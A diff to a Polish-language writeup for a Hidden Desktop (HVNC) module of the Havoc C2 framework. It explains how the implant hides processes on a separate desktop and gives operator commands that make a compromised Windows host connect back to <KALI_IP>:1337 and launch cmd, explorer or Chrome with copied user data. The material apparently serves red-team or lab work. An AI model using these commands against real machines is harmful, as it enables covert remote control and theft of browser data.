@@ -1,4 +1,4 @@
-# Writeup — havoc-hiddendesktop
+# Writeup — hiddendesktop
 
 Hidden Desktop (HVNC) to nie RDP i nie VNC. Implant robi `CreateDesktop` / `SetThreadDesktop` na **osobnym WinStation desktopie**. Procesy tam nie widać na konsoli użytkownika. Operator dostaje drugie okno (u nas `HVNC Server.exe` pod Wine na Kali), a BOF na Demonie: mysz/klawiatura + zrzuty okien (`PrintWindow`).
 
@@ -72,11 +72,11 @@ make x64 && make server
 python3 scripts/hd-server.py        # probes wine64 + HVNC exe, START → :1337
 # LHOST: local NICs, WAN (public IP), or DNS name — implant gethostbyname
 # CLI: ./scripts/hd-listen.sh
-# Havoc: Load Script bin/hidden-desktop.py
+# Scripts → Load bin/hidden-desktop.py
 # Demon Admin (nie SYSTEM):
-HiddenDesktop <KALI_IP> 1337
-hd-launch-cmd
-hd-launch-explorer
+hiddendesktop <KALI_IP> 1337
+hiddendesktop cmd
+hiddendesktop explorer
 ```
 
 Firewall: Kali INPUT tcp/1337; Windows outbound 1337. Sesja interaktywna (konsola), nie session 0.
@@ -85,7 +85,7 @@ Firewall: Kali INPUT tcp/1337; Windows outbound 1337. Sesja interaktywna (konsol
 
 Nie reloaduj `hidden-desktop.py` w trakcie sesji (nazwa desktopu jest w RAM loadera).  
 Nie odpalaj HVNC z SYSTEM.  
-Chrome (`hd-launch-chrome`) kopiuje User Data — ciężkie.  
+Chrome (`hiddendesktop chrome`) kopiuje User Data — ciężkie.  
 Dwa `[+] New Connection` / Reconnect w Wine = input + desktop; wtedy Quality → High.
 
 ## Credit
